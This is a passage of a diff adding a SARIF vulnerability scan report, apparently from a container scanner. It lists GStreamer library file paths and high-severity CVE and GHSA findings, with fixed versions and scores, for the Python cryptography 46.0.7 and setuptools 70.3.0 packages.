+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgsturidownloader-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstva-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstvulkan-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstwayland-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstwebrtc-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/lib/aarch64-linux-gnu/libgstwebrtcnice-1.0.so.0.2402.0"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/doc/gstreamer1.0-plugins-bad/copyright"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/doc/libgstreamer-plugins-bad1.0-0/changelog.Debian.gz"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/doc/libgstreamer-plugins-bad1.0-0/copyright"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/device/dvd.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/avi.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/flv.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/mkv.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/mp3.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/mp4.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/oga.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/ogv.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/ts.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/file-extension/webm.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/encoding-profiles/online-services/youtube.gep"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/presets/GstFreeverb.prs"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/share/gstreamer-1.0/presets/GstVoAmrwbEnc.prs"
+                }
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "GHSA-537c-gmf6-5ccf",
+          "ruleIndex": 1,
+          "kind": "fail",
+          "level": "error",
+          "message": {
+            "text": "Vulnerability   :GHSA-537c-gmf6-5ccf                           \nSeverity        :HIGH                                          \nPackage         :pkg:pypi/cryptography@46.0.7                  \nAffected range  :>=0.5.0,<48.0.1                               \nFixed version   :48.0.1                                        \nCVSS Score      :7.5                                           \nCVSS Vector     :CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H  \n"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/app/.venv/lib/python3.12/site-packages/cryptography-46.0.7.dist-info/METADATA"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/app/.venv/lib/python3.12/site-packages/cryptography-46.0.7.dist-info/RECORD"
+                }
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2025-47273",
+          "ruleIndex": 2,
+          "kind": "fail",
+          "level": "error",
+          "message": {
+            "text": "Vulnerability    :CVE-2025-47273                                                       \nSeverity         :HIGH                                                                 \nPackage          :pkg:pypi/setuptools@70.3.0                                           \nAffected range   :<78.1.1                                                              \nFixed version    :78.1.1                                                               \nCVSS Score       :7.7                                                                  \nCVSS Vector      :CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:H/VA:N/SC:N/SI:N/SA:N/E:P  \nEPSS Score       :0.016200                                                             \nEPSS Percentile  :0.773050                                                             \n"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/usr/local/lib/python3.12/dist-packages/pip/_vendor/bom.cdx.json"
+                }
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-69247",
+          "ruleIndex": 3,
+          "kind": "fail",
+          "level": "error",
+          "message": {
+            "text": "Vulnerability    :CVE-2026-69247                                                   \nSeverity         :HIGH                                                             \nPackage          :pkg:pypi/cryptography@46.0.7                                     \nAffected range   :>=44.0.0,<50.0.0                                                 \nFixed version    :50.0.0                                                           \nCVSS Score       :8.2                                                              \nCVSS Vector      :CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N  \nEPSS Score       :0.002130                                                         \nEPSS Percentile  :0.121270                                                         \n"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/app/.venv/lib/python3.12/site-packages/cryptography-46.0.7.dist-info/METADATA"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/app/.venv/lib/python3.12/site-packages/cryptography-46.0.7.dist-info/RECORD"
+                }
+              }
+            }
+          ]
+        },
+        {
+          "ruleId": "CVE-2026-69249",
+          "ruleIndex": 4,
+          "kind": "fail",
+          "level": "error",
+          "message": {
+            "text": "Vulnerability    :CVE-2026-69249                                                   \nSeverity         :HIGH                                                             \nPackage          :pkg:pypi/cryptography@46.0.7                                     \nAffected range   :>=42.0.0,<49.0.0                                                 \nFixed version    :49.0.0                                                           \nCVSS Score       :8.7                                                              \nCVSS Vector      :CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N  \nEPSS Score       :0.002620                                                         \nEPSS Percentile  :0.188970                                                         \n"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/app/.venv/lib/python3.12/site-packages/cryptography-46.0.7.dist-info/METADATA"
+                }
+              }
+            },
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "/app/.venv/lib/python3.12/site-packages/cryptography-46.0.7.dist-info/RECORD"
+                }
+              }
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
